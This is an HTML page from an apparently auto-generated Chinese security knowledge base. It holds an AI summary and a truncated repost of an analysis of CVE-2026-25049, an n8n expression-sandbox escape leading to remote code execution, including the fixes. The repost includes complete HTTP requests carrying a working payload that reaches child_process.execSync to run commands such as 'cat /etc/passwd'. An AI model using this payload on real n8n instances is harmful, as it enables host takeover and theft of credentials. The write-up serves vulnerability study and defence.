@@ -1,0 +1,301 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CVE-2026-25049：n8n表达式解构赋值沙箱逃逸后端调用链深度解析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CVE-2026-25049：n8n表达式解构赋值沙箱逃逸后端调用链深度解析</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-02-06
+ · 作者：waxia · <a href="https://xz.aliyun.com/news/91589" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【匹配依据】n8n 是当前主流的开源 AI Agent/工作流自动化构建平台（深度集成 LangChain 等 AI 框架，被广泛用于构建智能体工作流），本漏洞为其表达式引擎的高危沙箱逃逸 RCE（CVSS 9.4），直接威胁 AI Agent 运行基础设施与 Agent 凭据安全，故匹配 AI Agent安全 标签。
+
+【攻击事件背景】
+CVE-2026-25049 是 n8n 表达式求值引擎的沙箱逃逸漏洞。在 1.123.17 和 2.5.2 版本之前，拥有创建或修改工作流权限的认证用户可滥用工作流参数中的精心构造表达式，在运行 n8n 的主机上触发非预期的系统命令执行。漏洞由 Endor Labs 报告，CVSS 评分 9.4（严重）。对部署 AI Agent 的 n8n 实例而言，攻击者可完全接管 Agent 宿主机，窃取 LLM API 密钥、Agent 凭据与业务数据，属于典型的 AI Agent 基础设施安全风险。
+
+【时间线】
+- 漏洞存在于 &lt; 1.123.17 及 2.x 系列 &lt; 2.5.2 的所有版本
+- Endor Labs 发现并报告漏洞（含类型混淆问题）
+- 官方在 1.123.17 与 2.5.2 版本中发布修复
+- CVE-2026-25049 编号分配，安全公告 GHSA-v98v-ff95-f3cp 发布
+- 2026-02-06 本文发布，对漏洞后端调用链进行深度解析
+
+【攻击原理】
+1. 表达式引擎机制：n8n 工作流参数中 {{...}} 包裹的内容由 FunctionEvaluator.evaluate() 求值，引擎先对表达式进行 AST 转换与安全检查，再通过 new Function() 编译执行，并以沙箱上下文对象作为 this
+2. 解构赋值绕过：恶意表达式利用 const {constructor} = this 的解构赋值语法绕过 AST 安全检查（检查逻辑未覆盖解构赋值形式）
+3. 原型链逃逸：this.constructor 指向 Object 构造函数，constructor.constructor 即获得 Function 构造函数
+4. 逃逸函数：Function(&#39;return process&#39;)() 获取 process 对象，突破沙箱边界
+5. 命令执行：process.mainModule.require(&#39;child_process&#39;) 加载子进程模块，execSync 执行任意系统命令
+
+【攻击详情】
+第一阶段（恶意工作流注入）：认证攻击者（需 workflow:create 权限）通过 POST /rest/workflows 提交包含恶意 jsCode 表达式的工作流。后端调用链：WorkflowsController.create() → new WorkflowEntity() 并 Object.assign 复制恶意表达式 → validateEntity() 仅验证实体结构、不检查表达式内容 → addNodeIds() 生成节点 ID → 事务保存至数据库 → 返回成功响应。
+第二阶段（触发执行）：通过 POST /rest/workflows/{id}/run 手动运行工作流，路由至 workflowExecutionService.executeManually()，创建工作流运行器并执行。
+第三阶段（沙箱逃逸与 RCE）：Code.node.ts 的 getNodeParameter() 检测到 {{ 前缀后调用表达式引擎；getFunction() 通过 new Function(&#39;E&#39;, code) 编译表达式并缓存；fn.call(data) 以沙箱上下文对象为 this 执行恶意函数；解构赋值链式获取 Function 构造函数 → return process → require(&#39;child_process&#39;) → execSync(&#39;id; uname -a; cat /etc/passwd&#39;)；命令输出经沙箱返回值直接回传前端，完成任意 RCE。
+
+【攻击特征】
+- 认证后攻击：需持有工作流创建/修改权限的合法账号，属授权内滥用而非未授权入侵
+- 经典 JS 沙箱逃逸手法：利用原型链 constructor.constructor 获取 Function 构造函数，与 vm2、AngularJS 等历史沙箱逃逸漏洞同源
+- 解构赋值绕过：利用 AST 安全检查未覆盖解构赋值语法这一盲区
+- 多重绕过向量：箭头函数 this 绑定绕过执行上下文隔离、getNodeParameter 类型混淆（传入非字符串值绕过检查）
+- 结果直接回显：命令执行输出通过沙箱返回值回传前端，便于攻击者交互式利用
+- 危害面向 AI Agent 基础设施：逃逸后可窃取 Agent 配置中的 LLM API Key、OAuth 凭据、数据库连接串等敏感信息，并可进一步威胁同主机其他服务
+
+【修复措施】
+- getExpressionCode() 新增解构赋值检查
+- 扩展运行时黑名单，兜底 AST 检查遗漏，确保危险属性无法被访问
+- 修复所有函数类型的执行上下文隔离（含箭头函数 this 绑定问题）
+- getNodeParameter 等流程增加运行时类型检查，防御类型混淆攻击</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T23:12:54</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">漏洞描述
+N8N 是一个开源的工作流程自动化平台。在1.123.17和2.5.2版本之前，拥有创建或修改工作流权限的认证用户可以滥用工作流参数中的精心设计表达式，在运行n8n的主机上触发非预期的系统命令执行。这个问题已在1.123.17和2.5.2版本中得到修补
+漏洞影响
+评分：9.4
+版本：
+&lt; 1.123.17； 2.x系列版本 &lt; 2.5.2
+漏洞分析
+恶意请求构造
+POST /rest/workflows HTTP/1.1
+Host: vulnerable-n8n.example.com:5678
+Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9...
+Content-Type: application/json
+Content-Length: 847
+
+{
+  &#34;name&#34;: &#34;Data Processing Workflow&#34;,
+  &#34;nodes&#34;: [{
+    &#34;name&#34;: &#34;Execute System Command&#34;,
+    &#34;type&#34;: &#34;n8n-nodes-base.code&#34;,
+    &#34;position&#34;: [250, 300],
+    &#34;parameters&#34;: {
+      &#34;jsCode&#34;: &#34;={{ (() =&gt; {\n  const {constructor} = $input;\n  const F = constructor.constructor;\n  const proc = F(&#39;return process&#39;)();\n  const cp = proc.mainModule.require(&#39;child_process&#39;);\n  return cp.execSync(&#39;id; uname -a; cat /etc/passwd | head -5&#39;).toString();\n})() }}&#34;,
+      &#34;mode&#34;: &#34;runOnceForAllItems&#34;
+    }
+  }]
+}
+后端触发链
+创建我们的恶意工作流
+packages\cli\src\server.ts
+激活所有控制器
+​
+路由到 WorkflowsController.create()
+const newWorkflow = new WorkflowEntity();
+
+		Object.assign(newWorkflow, req.body);
+创建实体对象，并复制我们的恶意表达式
+​
+await validateEntity(newWorkflow);
+验证实体结构，但是不检查表达式
+​
+WorkflowHelpers.addNodeIds(newWorkflow);
+给我们的恶意节点生成ID
+​
+const savedWorkflow = await dbManager.transaction(async (transactionManager) =&gt; {
+			const { projectId, parentFolderId } = req.body;
+			project =
+				projectId === undefined
+					? await this.projectRepository.getPersonalProjectForUser(req.user.id, transactionManager)
+					: await this.projectService.getProjectWithScope(
+							req.user,
+							projectId,
+							[&#39;workflow:create&#39;],
+							transactionManager,
+						);
+
+			if (typeof projectId === &#39;string&#39; &amp;&amp; project === null) {
+				throw new BadRequestError(
+					&#34;You don&#39;t have the permissions to save the workflow in this project.&#34;,
+				);
+			}
+
+			// Safe guard in case the personal project does not exist for whatever reason.
+			if (project === null) {
+				throw new UnexpectedError(&#39;No personal project found&#39;);
+			}
+
+			const workflow = await transactionManager.save&lt;WorkflowEntity&gt;(newWorkflow);
+保存到数据库
+​
+最后返回成功响应
+​
+运行工作流
+POST /rest/workflows/abc123-def456/run HTTP/1.1
+Host: vulnerable-n8n.example.com:5678
+Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9...
+Content-Type: application/json
+Content-Length: 512
+
+{
+  &#34;workflowData&#34;: {
+    &#34;id&#34;: &#34;abc123-def456&#34;,
+    &#34;nodes&#34;: [{
+      &#34;id&#34;: &#34;malicious-node-001&#34;,
+      &#34;name&#34;: &#34;Execute System Command&#34;,
+      &#34;type&#34;: &#34;n8n-nodes-base.code&#34;,
+      &#34;parameters&#34;: {
+        &#34;jsCode&#34;: &#34;={{ (() =&gt; {\n  const {constructor} = $input;\n  const F = constructor.constructor;\n  const proc = F(&#39;return process&#39;)();\n  const cp = proc.mainModule.require(&#39;child_process&#39;);\n  return cp.execSync(&#39;id&#39;).toString();\n})() }}&#34;
+      }
+    }]
+  }
+}
+packages\cli\src\workflows\workflows.controller.ts
+匹配
+abc123-def456/run
+return await this.workflowExecutionService.executeManually(
+			req.body,
+			req.user,
+			req.headers[&#39;push-ref&#39;],
+		);
+在这里执行工作流
+​
+packages\cli\src\workflows\workflow-execution.service.ts
+创建工作流运行器并运行，
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
